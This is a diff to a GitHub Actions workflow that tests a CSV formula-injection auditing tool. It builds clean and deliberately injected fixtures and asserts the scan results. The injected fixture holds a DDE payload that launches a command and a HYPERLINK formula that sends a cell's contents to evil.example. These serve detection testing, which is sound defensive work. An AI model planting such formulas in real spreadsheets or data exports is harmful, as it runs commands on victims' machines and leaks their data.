@@ -5,15 +5,168 @@ on:
     branches: [main]
   pull_request:
     branches: [main]
+  workflow_dispatch:
+
+permissions:
+  contents: read
 
 jobs:
   test:
+    name: 'Unit & CLI Tests (Node ${{ matrix.node-version }})'
     runs-on: ubuntu-latest
+    strategy:
+      fail-fast: false
+      matrix:
+        node-version: [20, 22]
     steps:
       - uses: actions/checkout@v4
       - uses: actions/setup-node@v4
         with:
-          node-version: "22"
-      - run: npm test
-      - run: ./bin/csv-formula-audit.mjs --version
-      - run: node bin/csv-formula-audit.mjs --demo --expect-fail
+          node-version: ${{ matrix.node-version }}
+      - name: Verify executable bits
+        run: |
+          test -x ./bin/csv-formula-audit.mjs
+          test -x ./scripts/run-action.mjs
+      - name: Run full test suite
+        run: npm test
+      - name: Verify CLI version and demo mode
+        run: |
+          ./bin/csv-formula-audit.mjs --version
+          node bin/csv-formula-audit.mjs --demo --expect-fail
+
+  dogfood-action:
+    name: 'Dogfood GitHub Action (uses: ./)'
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Create clean & formula-injected CSV/TSV fixtures
+        run: |
+          node <<'EOF'
+          const fs = require('node:fs');
+          const path = require('node:path');
+          const root = path.join(process.env.RUNNER_TEMP, 'dogfood-fixtures');
+          fs.mkdirSync(path.join(root, 'clean'), { recursive: true });
+          fs.mkdirSync(path.join(root, 'injected'), { recursive: true });
+
+          fs.writeFileSync(
+            path.join(root, 'clean', 'leads.csv'),
+            [
+              'email,full_name,company,balance,signup_date,phone',
+              'alice@acme.io,Alice Chen,Acme Labs,-42.50,2026-01-15,+1-555-234-5678',
+              'bob@acme.io,Bob Patel,Northstar,+1250.00,2026-01-16,+1-555-987-6543',
+            ].join('\n') + '\n',
+            'utf8',
+          );
+
+          fs.writeFileSync(
+            path.join(root, 'clean', 'extra.tsv'),
+            [
+              'email\tfull_name\tcompany\tbalance\tsignup_date\tphone',
+              'carol@acme.io\tCarol Lee\tDelta Dev\t-19.95\t2026-01-17\t+44 20 7946 0958',
+            ].join('\n') + '\n',
+            'utf8',
+          );
+
+          fs.writeFileSync(
+            path.join(root, 'injected', 'dirty.csv'),
+            '\uFEFF' + [
+              'email,company,notes,balance',
+              'alice@acme.io,"=cmd|\' /C calc\'!A0","=HYPERLINK(""https://evil.example/?x=""&A2,""View"")",-42.50',
+              'ALICE@ACME.IO,Acme,+1+1,+100.00',
+            ].join('\n') + '\n',
+            'utf8',
+          );
+          EOF
+
+      - name: Audit clean CSV/TSV fixture directory
+        id: clean_audit
+        uses: ./
+        with:
+          path: ${{ runner.temp }}/dogfood-fixtures/clean
+          dedupe-key: email
+          fail-on-issues: 'true'
+          write-summary: 'true'
+
+      - name: Assert clean fixture outputs
+        env:
+          OUT_STATUS: ${{ steps.clean_audit.outputs.status }}
+          OUT_FILES: ${{ steps.clean_audit.outputs.files-scanned }}
+          OUT_FORMULAS: ${{ steps.clean_audit.outputs.formula-injections }}
+          OUT_ISSUES: ${{ steps.clean_audit.outputs.issues-found }}
+        run: |
+          test "$OUT_STATUS" = "pass"
+          test "$OUT_FILES" = "2"
+          test "$OUT_FORMULAS" = "0"
+          test "$OUT_ISSUES" = "0"
+
+      - name: Audit formula-injected fixture (fail-on-issues=false)
+        id: injected_soft
+        uses: ./
+        with:
+          path: ${{ runner.temp }}/dogfood-fixtures/injected
+          dedupe-key: email
+          fail-on-issues: 'false'
+          write-summary: 'true'
+
+      - name: Assert injected soft-mode outputs
+        env:
+          OUT_STATUS: ${{ steps.injected_soft.outputs.status }}
+          OUT_FILES: ${{ steps.injected_soft.outputs.files-scanned }}
+          OUT_FORMULAS: ${{ steps.injected_soft.outputs.formula-injections }}
+          OUT_ISSUES: ${{ steps.injected_soft.outputs.issues-found }}
+        run: |
+          test "$OUT_STATUS" = "fail"
+          test "$OUT_FILES" = "1"
+          test "$OUT_FORMULAS" = "3"
+          test "$OUT_ISSUES" = "5"
+
+      - name: Audit formula-injected fixture (fail-on-issues=true, expect step failure)
+        id: injected_strict
+        continue-on-error: true
+        uses: ./
+        with:
+          path: ${{ runner.temp }}/dogfood-fixtures/injected/dirty.csv
+          dedupe-key: email
+          fail-on-issues: 'true'
+          write-summary: 'false'
+
+      - name: Assert strict-mode failure & outputs
+        env:
+          OUTCOME: ${{ steps.injected_strict.outcome }}
+          OUT_STATUS: ${{ steps.injected_strict.outputs.status }}
+          OUT_FILES: ${{ steps.injected_strict.outputs.files-scanned }}
+          OUT_FORMULAS: ${{ steps.injected_strict.outputs.formula-injections }}
+          OUT_ISSUES: ${{ steps.injected_strict.outputs.issues-found }}
+        run: |
+          test "$OUTCOME" = "failure"
+          test "$OUT_STATUS" = "fail"
+          test "$OUT_FILES" = "1"
+          test "$OUT_FORMULAS" = "3"
+          test "$OUT_ISSUES" = "5"
+
+      - name: Audit repo root with default inputs
+        id: default_path
+        uses: ./
+
+      - name: Assert default inputs & verify step summary output
+        env:
+          OUT_STATUS: ${{ steps.default_path.outputs.status }}
+          OUT_FILES: ${{ steps.default_path.outputs.files-scanned }}
+          OUT_FORMULAS: ${{ steps.default_path.outputs.formula-injections }}
+          OUT_ISSUES: ${{ steps.default_path.outputs.issues-found }}
+        run: |
+          test "$OUT_STATUS" = "pass"
+          test "$OUT_FILES" = "0"
+          test "$OUT_FORMULAS" = "0"
+          test "$OUT_ISSUES" = "0"
+          SUMMARY_CHECK="$RUNNER_TEMP/verify-summary.md"
+          : > "$SUMMARY_CHECK"
+          GITHUB_STEP_SUMMARY="$SUMMARY_CHECK" \
+            INPUT_PATH="$RUNNER_TEMP/dogfood-fixtures/injected" \
+            INPUT_DEDUPE_KEY="email" \
+            INPUT_FAIL_ON_ISSUES="false" \
+            INPUT_WRITE_SUMMARY="true" \
+            ./scripts/run-action.mjs
+          grep -q "CSV Formula Injection Audit — FAIL" "$SUMMARY_CHECK"
+          grep -F -q '=cmd\|' "$SUMMARY_CHECK"
